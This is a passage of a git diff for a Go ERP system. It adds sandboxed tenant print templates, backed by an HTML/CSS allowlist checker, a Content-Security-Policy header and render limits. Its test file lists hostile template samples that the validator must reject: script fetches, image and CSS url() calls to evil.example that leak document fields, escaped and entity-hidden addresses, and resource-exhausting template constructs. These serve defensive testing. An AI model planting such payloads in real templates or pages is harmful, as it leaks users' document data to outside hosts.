++	if err := c.list(b.List, inRange); err != nil {
++		return err
++	}
++	return c.list(b.ElseList, inRange)
++}
++
++// dotField reports whether a pipeline is just a field of the current value
++// (.Rows, .Table.Rows), with or without declared variables. Such a range
++// walks part of the data it is in, never the whole of it again.
++func dotField(pipe *parse.PipeNode) bool {
++	if pipe == nil || len(pipe.Cmds) != 1 || len(pipe.Cmds[0].Args) != 1 {
++		return false
++	}
++	_, ok := pipe.Cmds[0].Args[0].(*parse.FieldNode)
++	return ok
++}
++
++// templateErrorText turns "template: custom:3: ..." into "строка 3: ...".
++func templateErrorText(err error) string {
++	text := err.Error()
++	if i := strings.Index(text, customTemplateName+":"); i >= 0 {
++		text = "строка " + text[i+len(customTemplateName)+1:]
++	}
++	return undefinedFunction.ReplaceAllString(text, "функция $1 в шаблоне печати недоступна")
++}
++
++var undefinedFunction = regexp.MustCompile(`function "([^"]+)" not defined`)
++
++// errOutputTooLarge stops a template whose page outgrows MaxCustomOutputBytes.
++var errOutputTooLarge = errors.New("print output too large")
++
++type limitedWriter struct {
++	buf   bytes.Buffer
++	limit int
++}
++
++func (w *limitedWriter) Write(p []byte) (int, error) {
++	if w.buf.Len()+len(p) > w.limit {
++		return 0, errOutputTooLarge
++	}
++	return w.buf.Write(p)
++}
++
++// render runs the template on data and returns the whole page: the
++// platform's head with the policy, then the template's checked body.
++func (t *customTemplate) render(data *printmodel.PrintData) ([]byte, error) {
++	out := &limitedWriter{limit: MaxCustomOutputBytes}
++	view := customView{FormLabel: data.FormLabel, Table: data.Table}
++	if err := t.tmpl.ExecuteTemplate(out, customTemplateName, view); err != nil {
++		if errors.Is(err, errOutputTooLarge) {
++			return nil, apperror.NewValidation(fmt.Sprintf("Печатная форма получилась больше %d МиБ", MaxCustomOutputBytes>>20))
++		}
++		return nil, apperror.NewValidation("Шаблон не выполнился: " + templateErrorText(err))
++	}
++	if err := checkPrintedHTML(out.buf.Bytes()); err != nil {
++		return nil, err
++	}
++	var page bytes.Buffer
++	page.Grow(out.buf.Len() + 512)
++	page.WriteString(`<!DOCTYPE html><html lang="ru"><head><meta charset="utf-8"><meta http-equiv="Content-Security-Policy" content="`)
++	page.WriteString(PrintCSP)
++	page.WriteString(`"><title>`)
++	page.WriteString(template.HTMLEscapeString(data.FormLabel))
++	page.WriteString("</title></head><body>")
++	page.Write(out.buf.Bytes())
++	page.WriteString("</body></html>")
++	return page.Bytes(), nil
++}
++
++// customCache keeps built templates by the hash of their text, so a saved
++// template is built once per server and any change of text builds anew.
++type customCache struct {
++	mu    sync.Mutex
++	items map[[32]byte]*customTemplate
++}
++
++func (c *customCache) get(body string) (*customTemplate, error) {
++	key := sha256.Sum256([]byte(body))
++	c.mu.Lock()
++	t := c.items[key]
++	c.mu.Unlock()
++	if t != nil {
++		return t, nil
++	}
++	t, err := CompileCustom(body)
++	if err != nil {
++		return nil, err
++	}
++	c.mu.Lock()
++	if c.items == nil || len(c.items) >= maxCompiledTemplates {
++		c.items = make(map[[32]byte]*customTemplate)
++	}
++	c.items[key] = t
++	c.mu.Unlock()
++	return t, nil
++}
++
++// WithOverrides makes the renderer print a form with the tenant's own
++// template when it has one.
++func (r *Renderer) WithOverrides(store printmodel.TemplateOverrides) *Renderer {
++	r.overrides = store
++	return r
++}
++
++// RenderForm writes the page of a document's print form: the tenant's own
++// template of the form when there is one, else the built-in template.
++func (r *Renderer) RenderForm(ctx context.Context, w io.Writer, entityKey string, form printmodel.PrintFormDef, data *printmodel.PrintData) error {
++	if r.overrides != nil {
++		override, err := r.overrides.Get(ctx, entityKey, form.Name)
++		if err != nil {
++			return fmt.Errorf("read print template of %s/%s: %w", entityKey, form.Name, err)
++		}
++		if override != nil {
++			page, err := r.RenderCustom(override.Body, data)
++			if err != nil {
++				return err
++			}
++			_, err = w.Write(page)
++			return err
++		}
++	}
++	return r.Render(w, form.Template, data)
++}
++
++// RenderCustom builds and runs a custom template on data.
++func (r *Renderer) RenderCustom(body string, data *printmodel.PrintData) ([]byte, error) {
++	t, err := r.custom.get(body)
++	if err != nil {
++		return nil, err
++	}
++	return t.render(data)
++}
++
++// ValidateCustom checks a template before it is saved: its text, and a run on
++// a sample form, whose output must keep to the rules as well.
++func (r *Renderer) ValidateCustom(body string) error {
++	_, err := r.RenderCustom(body, SamplePrintData("Образец"))
++	return err
++}
++
++// Sample is SamplePrintData for the template service.
++func (r *Renderer) Sample(label string) *printmodel.PrintData { return SamplePrintData(label) }
++
++// SamplePrintData is a filled form for checking and previewing a template
++// without a document.
++func SamplePrintData(label string) *printmodel.PrintData {
++	return &printmodel.PrintData{
++		FormLabel: label,
++		Table: &printmodel.PrintTable{
++			Title:    label,
++			Subtitle: "№ 00001 от 21.12.2026",
++			HeaderRows: [][]printmodel.PrintHeaderField{
++				{{Label: "Организация", Value: "ООО «Пример»"}, {Label: "Контрагент", Value: "ООО «Покупатель»"}},
++				{{Label: "Склад", Value: "Основной склад"}},
++			},
++			Columns: []string{"№", "Номенклатура", "Количество", "Цена", "Сумма"},
++			Rows: []printmodel.PrintTableRow{
++				{Values: []string{"1", "Фильтр масляный", "2", "450,00", "900,00"}},
++				{Values: []string{"2", "Свеча зажигания", "4", "275,00", "1 100,00"}},
++			},
++			Totals:         []printmodel.PrintTotalLine{{Label: "Итого", Value: "2 000,00 RUB", Grand: true}},
++			SignatureBlock: printmodel.HorizontalSignatures("Отпустил", "Получил"),
++		},
++	}
++}
+diff --git a/internal/infrastructure/printing/custom_test.go b/internal/infrastructure/printing/custom_test.go
+new file mode 100644
+index 00000000..7feb3ff4
+--- /dev/null
++++ b/internal/infrastructure/printing/custom_test.go
+@@ -0,0 +1,199 @@
++package printing
++
++import (
++	"bytes"
++	"context"
++	"fmt"
++	"strings"
++	"testing"
++
++	"github.com/alex-bogatiuk/metapus/internal/core/apperror"
++	printmodel "github.com/alex-bogatiuk/metapus/internal/domain/printing"
++)
++
++func newRenderer(t *testing.T) *Renderer {
++	t.Helper()
++	r, err := NewRenderer()
++	if err != nil {
++		t.Fatal(err)
++	}
++	return r
++}
++
++func isValidation(err error) bool {
++	app, ok := apperror.AsAppError(err)
++	return ok && app.Code == apperror.CodeValidation
++}
++
++func TestTheBuiltInFormAsACustomTemplatePrintsTheSameTable(t *testing.T) {
++	r := newRenderer(t)
++	data := SamplePrintData("Расходная накладная")
++	page, err := r.RenderCustom(DefaultCustomBody, data)
++	if err != nil {
++		t.Fatal(err)
++	}
++	text := string(page)
++	for _, want := range []string{"Фильтр масляный", "1 100,00", "2 000,00 RUB", "Отпустил", `<title>Расходная накладная</title>`} {
++		if !strings.Contains(text, want) {
++			t.Errorf("page lacks %q", want)
++		}
++	}
++	requirePolicyHeadsThePage(t, text)
++}
++
++// requirePolicyHeadsThePage: the page states its policy in its head before
++// any style or output, so a srcdoc frame obeys it from the first byte.
++func requirePolicyHeadsThePage(t *testing.T, text string) {
++	t.Helper()
++	csp := strings.Index(text, `<meta http-equiv="Content-Security-Policy" content="`+PrintCSP+`">`)
++	if csp < 0 || csp > strings.Index(text, "<title>") || csp > strings.Index(text, "<body>") {
++		t.Fatalf("policy must head the page: %.400s", text)
++	}
++}
++
++func TestTheBuiltInPageCarriesThePolicy(t *testing.T) {
++	r := newRenderer(t)
++	var buf bytes.Buffer
++	if err := r.Render(&buf, printmodel.TableTemplate, SamplePrintData("Инвойс")); err != nil {
++		t.Fatal(err)
++	}
++	requirePolicyHeadsThePage(t, buf.String())
++}
++
++func TestACustomTemplateMayNotReachTheNetworkOrRunCode(t *testing.T) {
++	r := newRenderer(t)
++	for name, body := range map[string]string{
++		"image by address":      `<img src="https://evil.example/p?{{.Table.Title}}">`,
++		"link":                  `<a href="https://evil.example/">{{.Table.Title}}</a>`,
++		"script":                `<script>fetch("https://evil.example")</script>`,
++		"frame":                 `<iframe srcdoc="x"></iframe>`,
++		"meta refresh":          `<meta http-equiv="refresh" content="0;url=https://evil.example/">`,
++		"base":                  `<base href="https://evil.example/">`,
++		"stylesheet link":       `<link rel="stylesheet" href="https://evil.example/s.css">`,
++		"bare link":             `<link>`,
++		"bare meta":             `<meta>`,
++		"form":                  `<form action="https://evil.example/"><button>x</button></form>`,
++		"event handler":         `<div onclick="x()">{{.Table.Title}}</div>`,
++		"style import":          `<style>@import "https://evil.example/s.css";</style>`,
++		"style address":         `<div style="background:url(https://evil.example/p)">x</div>`,
++		"style address quoted":  `<style>.a{background:url( 'https://evil.example/p')}</style>`,
++		"style escape":          `<style>.a{background:\75rl(https://evil.example/p)}</style>`,
++		"entity-hidden address": `<div style="background:&#117;rl(https://evil.example/p)">x</div>`,
++		"image-set":             `<style>.a{background:image-set("https://evil.example/p" 1x)}</style>`,
++		"svg":                   `<svg><image href="https://evil.example/p"/></svg>`,
++		"own head":              `<html><head></head><body>{{.Table.Title}}</body></html>`,
++		"doctype":               `<!DOCTYPE html><div>x</div>`,
++		"namespaced attribute":  `<div xlink:href="https://evil.example/">x</div>`,
++	} {
++		t.Run(name, func(t *testing.T) {
++			err := r.ValidateCustom(body)
++			if !isValidation(err) {
++				t.Fatalf("want a validation error, got %v", err)
++			}
++		})
++	}
++}
++
++func TestACustomTemplateKeepsToBoundedWork(t *testing.T) {
++	r := newRenderer(t)
++	nested := strings.Repeat("{{range .Table.Rows}}", 33) + strings.Repeat("{{end}}", 33)
++	for name, body := range map[string]string{
++		"own template":          `{{define "x"}}{{template "x" .}}{{end}}{{template "x" .}}`,
++		"block":                 `{{block "x" .}}y{{end}}`,
++		"foreign template":      `{{template "table.gohtml" .}}`,
++		"printf width":          `{{printf "%999999999d" 1}}`,
++		"call":                  `{{call .Table.Title}}`,
++		"range over a number":   `{{range 1000000000}}x{{end}}`,
++		"range over root again": `{{range .Table.Rows}}{{range $.Table.Rows}}{{end}}{{end}}`,
++		"range over a variable": `{{$rows := .Table.Rows}}{{range .Table.Rows}}{{range $rows}}{{end}}{{end}}`,
++		"with root in a range":  `{{range .Table.Rows}}{{with $.Table}}{{range .Rows}}{{end}}{{end}}{{end}}`,
++		"template in a range":   `{{range .Table.Rows}}{{template "table_form" $}}{{end}}`,
++		"too many ranges":       nested,
++		"too many calls":        strings.Repeat(`{{template "styles"}}`, 5),
++		"too long":              strings.Repeat("x", MaxCustomTemplateBytes+1),
++		"empty":                 "  \n",
++	} {
++		t.Run(name, func(t *testing.T) {
++			err := r.ValidateCustom(body)
++			if !isValidation(err) {
++				t.Fatalf("want a validation error, got %v", err)
++			}
++		})
++	}
++}
++
++func TestACustomTemplateWithAllowedConstructsPrints(t *testing.T) {
++	r := newRenderer(t)
++	body := `<style>.n{width:8mm} .logo{background:url("data:image/png;base64,iVBORw0KGgo=")}</style>
++<h1 class="title">{{.FormLabel}}</h1>
++{{with .Table}}<table>{{range $i, $row := .Rows}}<tr><td class="n">{{add $i 1}}</td>{{range .Values}}<td>{{.}}</td>{{end}}</tr>{{end}}</table>
++{{if gt (len .Totals) 0}}<p>{{(index .Totals 0).Value}}</p>{{end}}{{end}}
++<img alt="logo" src="data:image/png;base64,iVBORw0KGgo=">`
++	page, err := r.RenderCustom(body, SamplePrintData("Счёт"))
++	if err != nil {
++		t.Fatal(err)
++	}
++	for _, want := range []string{`<td class="n">2</td>`, "Свеча зажигания", "<p>2 000,00 RUB</p>"} {
++		if !strings.Contains(string(page), want) {
++			t.Errorf("page lacks %q", want)
++		}
++	}
++}
++
++func TestDocumentDataCannotOpenAnAddress(t *testing.T) {
++	r := newRenderer(t)
++	data := SamplePrintData(`"><img src=https://evil.example/p>`)
++	data.Table.Rows[0].Values[1] = `<img src="https://evil.example/p">`
++	page, err := r.RenderCustom(`<div title="{{.FormLabel}}">{{with .Table}}{{range .Rows}}{{range .Values}}<span>{{.}}</span>{{end}}{{end}}{{end}}</div>`, data)
++	if err != nil {
++		t.Fatal(err)
++	}
++	if strings.Contains(string(page), "<img") {
++		t.Fatalf("data made a tag: %s", page)
++	}
++}
++
++func TestACustomPageStopsAtItsLimitWhileRendering(t *testing.T) {
++	r := newRenderer(t)
++	data := SamplePrintData("Большая")
++	data.Table.Rows = make([]printmodel.PrintTableRow, 5000)
++	for i := range data.Table.Rows {
++		data.Table.Rows[i] = printmodel.PrintTableRow{Values: []string{fmt.Sprint(i)}}
++	}
++	// 1 KiB of static text a row: 5 MiB of page from a short template.
++	body := `{{with .Table}}{{range .Rows}}<p>` + strings.Repeat("x", 1024) + `</p>{{end}}{{end}}`
++	_, err := r.RenderCustom(body, data)
++	if !isValidation(err) || !strings.Contains(err.Error(), "МиБ") {
++		t.Fatalf("want the output limit, got %v", err)
++	}
++}
++
++type overrides map[string]string
++
++func (o overrides) Get(_ context.Context, entityKey, formName string) (*printmodel.TemplateOverride, error) {
++	body, ok := o[entityKey+"/"+formName]
++	if !ok {
++		return nil, nil
++	}
++	return &printmodel.TemplateOverride{EntityKey: entityKey, FormName: formName, Body: body, Version: 1}, nil
++}
++
++func TestAFormPrintsTheTenantTemplateAndTheBuiltInWithoutIt(t *testing.T) {
++	store := overrides{"goods_issue/standard": `<p class="own">{{.FormLabel}}</p>`}
++	r := newRenderer(t).WithOverrides(store)
++	form := printmodel.PrintFormDef{Name: "standard", Label: "Накладная", Template: printmodel.TableTemplate}
++	var own, builtIn bytes.Buffer
++	if err := r.RenderForm(context.Background(), &own, "goods_issue", form, SamplePrintData("Накладная")); err != nil {
++		t.Fatal(err)
++	}
++	if !strings.Contains(own.String(), `<p class="own">Накладная</p>`) {
++		t.Fatalf("the tenant template was not used: %s", own.String())
++	}
++	delete(store, "goods_issue/standard")
++	if err := r.RenderForm(context.Background(), &builtIn, "goods_issue", form, SamplePrintData("Накладная")); err != nil {
++		t.Fatal(err)
++	}
++	if strings.Contains(builtIn.String(), `class="own"`) || !strings.Contains(builtIn.String(), "lines-table") {
++		t.Fatalf("without the tenant template the built-in one prints: %.200s", builtIn.String())
++	}
++}
+diff --git a/internal/infrastructure/printing/printed_html.go b/internal/infrastructure/printing/printed_html.go
+new file mode 100644
+index 00000000..2bf7ee57
+--- /dev/null
++++ b/internal/infrastructure/printing/printed_html.go
+@@ -0,0 +1,129 @@
++package printing
++
++import (
++	"bytes"
++	"errors"
++	"fmt"
++	"io"
++	"regexp"
++	"strings"
++
++	"golang.org/x/net/html"
++
++	"github.com/alex-bogatiuk/metapus/internal/core/apperror"
++)
++
++// printedTags are the elements of a printed document. Everything that holds
++// an address or runs (links, frames, scripts, forms, media, meta, base) is
++// missing on purpose; images come inline.
++var printedTags = map[string]bool{
++	"div": true, "span": true, "p": true, "br": true, "hr": true,
++	"h1": true, "h2": true, "h3": true, "h4": true, "h5": true, "h6": true,
++	"b": true, "strong": true, "i": true, "em": true, "u": true, "s": true, "small": true, "sub": true, "sup": true,
++	"table": true, "thead": true, "tbody": true, "tfoot": true, "tr": true, "td": true, "th": true,
++	"caption": true, "colgroup": true, "col": true,
++	"ul": true, "ol": true, "li": true, "dl": true, "dt": true, "dd": true,
++	"section": true, "header": true, "footer": true, "article": true, "main": true,
++	"blockquote": true, "pre": true, "code": true, "style": true, "img": true,
++}
++
++// printedAttrs are the attributes any printed element may carry; none holds
++// an address. An image may also have src, of an inline picture only.
++var printedAttrs = map[string]bool{
++	"class": true, "id": true, "style": true, "title": true, "lang": true, "dir": true,
++	"colspan": true, "rowspan": true, "align": true, "valign": true, "width": true, "height": true,
++	"alt": true, "span": true,
++}
++
++var inlineImage = regexp.MustCompile(`^data:image/(png|jpeg|gif|webp);base64,[A-Za-z0-9+/=\s]+$`)
++
++// checkPrintedHTML checks the body a custom template wrote against the
++// printed-document rules and names the first thing that breaks them.
++func checkPrintedHTML(body []byte) error {
++	z := html.NewTokenizer(bytes.NewReader(body))
++	inStyle := false
++	for {
++		switch z.Next() {
++		case html.ErrorToken:
++			if errors.Is(z.Err(), io.EOF) {
++				return nil
++			}
++			return apperror.NewValidation("Шаблон выводит неразборчивый HTML")
++		case html.DoctypeToken:
++			return apperror.NewValidation("Шаблон пишет только содержимое страницы: <!DOCTYPE>, <html>, <head> и <body> добавляет платформа")
++		case html.StartTagToken, html.SelfClosingTagToken:
++			token := z.Token()
++			if err := checkPrintedTag(token); err != nil {
++				return err
++			}
++			inStyle = token.Data == "style"
++		case html.EndTagToken:
++			token := z.Token()
++			if !printedTags[token.Data] {
++				return forbiddenTag(token.Data)
++			}
++			inStyle = false
++		case html.TextToken:
++			if inStyle {
++				if err := checkPrintedCSS(string(z.Text()), "<style>"); err != nil {
++					return err
++				}
++			}
++		}
++	}
++}
++
++func checkPrintedTag(token html.Token) error {
++	if !printedTags[token.Data] {
++		return forbiddenTag(token.Data)
++	}
++	for _, attr := range token.Attr {
++		name := strings.ToLower(attr.Key)
++		switch {
++		case attr.Namespace != "":
++			return forbiddenAttr(token.Data, attr.Namespace+":"+name)
++		case name == "src" && token.Data == "img":
++			if !inlineImage.MatchString(strings.TrimSpace(attr.Val)) {
++				return apperror.NewValidation("В печатной форме изображение может быть только встроенным (src=\"data:image/png;base64,...\"): внешние адреса запрещены")
++			}
++		case name == "style":
++			if err := checkPrintedCSS(attr.Val, "style"); err != nil {
++				return err
++			}
++		case !printedAttrs[name]:
++			return forbiddenAttr(token.Data, name)
++		}
++	}
++	return nil
++}
++
++// checkPrintedCSS refuses what lets a style reach the network: imports,
++// addresses other than inline data, and escapes that could hide them.
++func checkPrintedCSS(css, where string) error {
++	lower := strings.ToLower(css)
++	switch {
++	case strings.Contains(lower, `\`):
++		return apperror.NewValidation(fmt.Sprintf("В стилях (%s) запрещены экранированные символы", where))
++	case strings.Contains(lower, "@import"), strings.Contains(lower, "image-set("), strings.Contains(lower, "expression("):
++		return apperror.NewValidation(fmt.Sprintf("В стилях (%s) запрещены @import и загрузка внешних ресурсов", where))
++	}
++	for rest := lower; ; {
++		i := strings.Index(rest, "url(")
++		if i < 0 {
++			return nil
++		}
++		rest = rest[i+len("url("):]
++		target := strings.TrimLeft(rest, " \t\r\n\"'")
++		if !strings.HasPrefix(target, "data:") {
++			return apperror.NewValidation(fmt.Sprintf("В стилях (%s) url() может указывать только на встроенные данные (data:)", where))
++		}
++	}
++}
++
++func forbiddenTag(name string) error {
++	return apperror.NewValidation(fmt.Sprintf("Тег <%s> в печатной форме запрещён", name))
++}
++
++func forbiddenAttr(tag, attr string) error {
++	return apperror.NewValidation(fmt.Sprintf("Атрибут %s у <%s> в печатной форме запрещён", attr, tag))
++}
+diff --git a/internal/infrastructure/printing/renderer.go b/internal/infrastructure/printing/renderer.go
+index 9e9ee0cb..17a5afe2 100644
+--- a/internal/infrastructure/printing/renderer.go
++++ b/internal/infrastructure/printing/renderer.go
+@@ -14,9 +14,12 @@ import (
+ //go:embed templates
+ var templateFS embed.FS
+ 
+-// Renderer renders print form HTML using embedded Go templates.
++// Renderer renders print form HTML using embedded Go templates, or a tenant's
++// own template of a form (see custom.go).
+ type Renderer struct {
+ 	templates *template.Template
++	overrides printmodel.TemplateOverrides
++	custom    customCache
+ }
+ 
+ // NewRenderer loads all embedded templates and returns a ready Renderer.
+diff --git a/internal/infrastructure/printing/templates/table.gohtml b/internal/infrastructure/printing/templates/table.gohtml
+index 63d3da81..fdcf8ab6 100644
+--- a/internal/infrastructure/printing/templates/table.gohtml
++++ b/internal/infrastructure/printing/templates/table.gohtml
+@@ -2,6 +2,7 @@
+ <html lang="ru">
+ <head>
+   <meta charset="utf-8">
++  <meta http-equiv="Content-Security-Policy" content="default-src 'none'; style-src 'unsafe-inline'; img-src data:; font-src data:; form-action 'none'; base-uri 'none'">
+   <title>{{.FormLabel}}</title>
+   {{template "styles" .}}
+ </head>
+diff --git a/internal/infrastructure/storage/postgres/currency_lookup.go b/internal/infrastructure/storage/postgres/currency_lookup.go
+index ddac0663..23a6d714 100644
+--- a/internal/infrastructure/storage/postgres/currency_lookup.go
++++ b/internal/infrastructure/storage/postgres/currency_lookup.go
+@@ -35,3 +35,37 @@ func CurrencyCodes(ctx context.Context, currencyIDs []id.ID) (map[id.ID]string,
+ 	}
+ 	return codes, nil
+ }
++
++// CurrencyUnit is a currency's ISO code and the decimal places of its minor
++// units, which a printed amount needs.
++type CurrencyUnit struct {
++	Code          string
++	DecimalPlaces int
++}
++
++// CurrencyUnits returns the codes and scales of the currencies among
++// currencyIDs, as CurrencyCodes returns the codes.
++func CurrencyUnits(ctx context.Context, currencyIDs []id.ID) (map[id.ID]CurrencyUnit, error) {
++	units := make(map[id.ID]CurrencyUnit, len(currencyIDs))
++	if len(currencyIDs) == 0 {
++		return units, nil
++	}
++	rows, err := MustGetTxManager(ctx).GetQuerier(ctx).Query(ctx,
++		`SELECT id, iso_code, decimal_places FROM cat_currencies WHERE id = ANY($1)`, currencyIDs)
++	if err != nil {
++		return nil, fmt.Errorf("read currency units: %w", err)
++	}
++	defer rows.Close()
++	for rows.Next() {
++		var currencyID id.ID
++		var unit CurrencyUnit
++		if err := rows.Scan(&currencyID, &unit.Code, &unit.DecimalPlaces); err != nil {
++			return nil, fmt.Errorf("scan currency unit: %w", err)
++		}
++		units[currencyID] = unit
++	}
++	if err := rows.Err(); err != nil {
++		return nil, fmt.Errorf("read currency units: %w", err)
++	}
++	return units, nil
++}
+diff --git a/internal/infrastructure/storage/postgres/print_template_repo.go b/internal/infrastructure/storage/postgres/print_template_repo.go
+new file mode 100644
+index 00000000..e006c4e5
+--- /dev/null
++++ b/internal/infrastructure/storage/postgres/print_template_repo.go
+@@ -0,0 +1,97 @@
++package postgres
++
++import (
++	"context"
++	"errors"
++	"fmt"
++
++	"github.com/jackc/pgx/v5"
++
++	"github.com/alex-bogatiuk/metapus/internal/domain/printing"
++)
++
++// PrintTemplateRepo keeps the tenant's own templates of print forms in
++// sys_print_templates of the tenant database bound to the context.
++type PrintTemplateRepo struct{}
++
++var _ printing.TemplateOverrideStore = PrintTemplateRepo{}
++
++const _printTemplateColumns = `entity_key, form_name, body, version, updated_by, updated_at`
++
++func scanPrintTemplate(row pgx.Row) (printing.TemplateOverride, error) {
++	var t printing.TemplateOverride
++	err := row.Scan(&t.EntityKey, &t.FormName, &t.Body, &t.Version, &t.UpdatedBy, &t.UpdatedAt)
++	return t, err
++}
++
++func (PrintTemplateRepo) Get(ctx context.Context, entityKey, formName string) (*printing.TemplateOverride, error) {
++	q := MustGetTxManager(ctx).GetQuerier(ctx)
++	t, err := scanPrintTemplate(q.QueryRow(ctx,
++		`SELECT `+_printTemplateColumns+` FROM sys_print_templates WHERE entity_key = $1 AND form_name = $2`, entityKey, formName))
++	if errors.Is(err, pgx.ErrNoRows) {
++		return nil, nil
++	}
++	if err != nil {
++		return nil, fmt.Errorf("read print template: %w", err)
++	}
++	return &t, nil
++}
++
++func (PrintTemplateRepo) List(ctx context.Context) ([]printing.TemplateOverride, error) {
++	q := MustGetTxManager(ctx).GetQuerier(ctx)
++	rows, err := q.Query(ctx, `SELECT `+_printTemplateColumns+` FROM sys_print_templates ORDER BY entity_key, form_name`)
++	if err != nil {
++		return nil, fmt.Errorf("read print templates: %w", err)
++	}
++	defer rows.Close()
++	var out []printing.TemplateOverride
++	for rows.Next() {
++		t, err := scanPrintTemplate(rows)
++		if err != nil {
++			return nil, fmt.Errorf("scan print template: %w", err)
++		}
++		out = append(out, t)
++	}
++	if err := rows.Err(); err != nil {
++		return nil, fmt.Errorf("read print templates: %w", err)
++	}
++	return out, nil
++}
++
++func (PrintTemplateRepo) Save(ctx context.Context, t printing.TemplateOverride, expected int) (int, error) {
++	q := MustGetTxManager(ctx).GetQuerier(ctx)
++	var version int
++	var err error
++	if expected == 0 {
++		err = q.QueryRow(ctx, `
++			INSERT INTO sys_print_templates (entity_key, form_name, body, version, updated_by, updated_at)
++			VALUES ($1, $2, $3, 1, $4, now())
++			ON CONFLICT (entity_key, form_name) DO NOTHING
++			RETURNING version`, t.EntityKey, t.FormName, t.Body, t.UpdatedBy).Scan(&version)
++	} else {
++		err = q.QueryRow(ctx, `
++			UPDATE sys_print_templates SET body = $3, version = version + 1, updated_by = $4, updated_at = now()
++			WHERE entity_key = $1 AND form_name = $2 AND version = $5
++			RETURNING version`, t.EntityKey, t.FormName, t.Body, t.UpdatedBy, expected).Scan(&version)
++	}
++	if errors.Is(err, pgx.ErrNoRows) {
++		return 0, printing.ErrTemplateChanged
++	}
++	if err != nil {
++		return 0, fmt.Errorf("write print template: %w", err)
++	}
++	return version, nil
++}
++
++func (PrintTemplateRepo) Delete(ctx context.Context, entityKey, formName string, expected int) error {
++	q := MustGetTxManager(ctx).GetQuerier(ctx)
++	tag, err := q.Exec(ctx, `DELETE FROM sys_print_templates WHERE entity_key = $1 AND form_name = $2 AND version = $3`,
++		entityKey, formName, expected)
++	if err != nil {
++		return fmt.Errorf("delete print template: %w", err)
++	}
++	if tag.RowsAffected() == 0 {
++		return printing.ErrTemplateChanged
++	}
++	return nil
++}
+diff --git a/internal/infrastructure/storage/postgres/settings_repo.go b/internal/infrastructure/storage/postgres/settings_repo.go
+index 96c6781f..c91174b1 100644
+--- a/internal/infrastructure/storage/postgres/settings_repo.go
++++ b/internal/infrastructure/storage/postgres/settings_repo.go
+@@ -5,6 +5,7 @@ import (
+ 	"errors"
+ 	"fmt"
+ 	"github.com/jackc/pgx/v5"
++	"time"
+ 
+ 	"github.com/alex-bogatiuk/metapus/internal/core/apperror"
+ 	appctx "github.com/alex-bogatiuk/metapus/internal/core/context"
+@@ -110,6 +111,25 @@ func PeriodLock(ctx context.Context) (settings.PeriodLockSettings, string, error
+ 	return lock, timezone, nil
+ }
+ 
++// TenantLocation is the tenant's time zone, which names the day of a
++// document; without settings or with an unknown zone it is UTC.
++func TenantLocation(ctx context.Context) (*time.Location, error) {
++	var timezone string
++	err := MustGetTxManager(ctx).GetQuerier(ctx).QueryRow(ctx,
++		`SELECT COALESCE(general->>'timezone', 'UTC') FROM sys_settings WHERE singleton = TRUE`).Scan(&timezone)
++	if errors.Is(err, pgx.ErrNoRows) {
++		return time.UTC, nil
++	}
++	if err != nil {
++		return nil, fmt.Errorf("read tenant timezone: %w", err)
++	}
++	location, err := time.LoadLocation(timezone)
++	if err != nil {
++		return time.UTC, nil
++	}
++	return location, nil
++}
++
+ // UpdateSection updates a single JSONB section with optimistic locking.
+ // Returns apperror.ErrConcurrentModification if version does not match.
+ func (r *SettingsRepo) UpdateSection(ctx context.Context, section string, data json.RawMessage, version int) (*settings.Settings, error) {
+diff --git a/pkg/sdk/postgres/postgres.go b/pkg/sdk/postgres/postgres.go
+index 41a0c5c7..36ca9df4 100644
+--- a/pkg/sdk/postgres/postgres.go
++++ b/pkg/sdk/postgres/postgres.go
+@@ -6,6 +6,7 @@ package postgres
+ 
+ import (
+ 	"context"
++	"time"
+ 
+ 	"github.com/alex-bogatiuk/metapus/internal/application/readaccess"
+ 	"github.com/alex-bogatiuk/metapus/internal/core/id"
+@@ -193,3 +194,15 @@ func ActiveAdminIDs(ctx context.Context) ([]id.ID, error) { return core.ActiveAd
+ func CurrencyCodes(ctx context.Context, currencyIDs []id.ID) (map[id.ID]string, error) {
+ 	return core.CurrencyCodes(ctx, currencyIDs)
+ }
++
++// CurrencyUnit is a currency's ISO code and minor-unit decimal places.
++type CurrencyUnit = core.CurrencyUnit
++
++// CurrencyUnits returns the codes and decimal places of the currencies among
++// currencyIDs, including currencies marked for deletion.
++func CurrencyUnits(ctx context.Context, currencyIDs []id.ID) (map[id.ID]core.CurrencyUnit, error) {
++	return core.CurrencyUnits(ctx, currencyIDs)
++}
++
++// TenantLocation is the tenant's time zone, which names the day of a document.
++func TenantLocation(ctx context.Context) (*time.Location, error) { return core.TenantLocation(ctx) }
+diff --git a/pkg/sdk/printing/printing.go b/pkg/sdk/printing/printing.go
+index cea53a6e..8b7001c2 100644
+--- a/pkg/sdk/printing/printing.go
++++ b/pkg/sdk/printing/printing.go
+@@ -26,7 +26,8 @@ type (
+ 	// PrintTableRow is a single line item row with pre-formatted cell values.
+ 	PrintTableRow = core.PrintTableRow
+ 	// PrintTotalLine is a label-value pair in the totals section.
+-	PrintTotalLine = core.PrintTotalLine
++	PrintTotalLine      = core.PrintTotalLine
++	PrintSignatureBlock = core.PrintSignatureBlock
+ )
+ 
+ const (
+@@ -40,3 +41,8 @@ const (
+ // NewPrintFormRegistry creates an empty registry. Document registrations
+ // declare their forms through v1.PrintFormsProvider.
+ func NewPrintFormRegistry() *core.PrintFormRegistry { return core.NewPrintFormRegistry() }
++
++// HorizontalSignatures is a row of signature lines with the given roles.
++func HorizontalSignatures(roles ...string) *core.PrintSignatureBlock {
++	return core.HorizontalSignatures(roles...)
++}
+diff --git a/pkg/sdk/printing/render/render.go b/pkg/sdk/printing/render/render.go
+index ba2bbf75..c9999eb1 100644
+--- a/pkg/sdk/printing/render/render.go
++++ b/pkg/sdk/printing/render/render.go
+@@ -24,6 +24,10 @@ func FormatRawUnits(v types.RawAmount, decimalPlaces int) string {
+ }
+ 
+ // NewRenderer loads all embedded templates and returns a ready Renderer.
++// FormatMoney writes minor units with dp decimal places, Russian style:
++// FormatMoney(123456, 2) is "1 234,56".
++func FormatMoney(v types.MinorUnits, dp int) string { return core.FormatMoney(v, dp) }
++
+ func NewRenderer() (*core.Renderer, error) { return core.NewRenderer() }
+ 
+ // RenderDOCX writes the printmodel.PrintTable data as a Word .docx file to w.
+diff --git a/pkg/sdk/registry/registry.go b/pkg/sdk/registry/registry.go
+index 91486133..afafee36 100644
+--- a/pkg/sdk/registry/registry.go
++++ b/pkg/sdk/registry/registry.go
+@@ -69,6 +69,8 @@ type (
+ 	AutoCatalog[T core.DefinitionProvider, PT CatalogModel[T]] = v1.AutoCatalog[T, PT]
+ 	// AutoDocument is a document declared from its model.
+ 	AutoDocument[T core.DefinitionProvider, PT DocumentModel[T]] = v1.AutoDocument[T, PT]
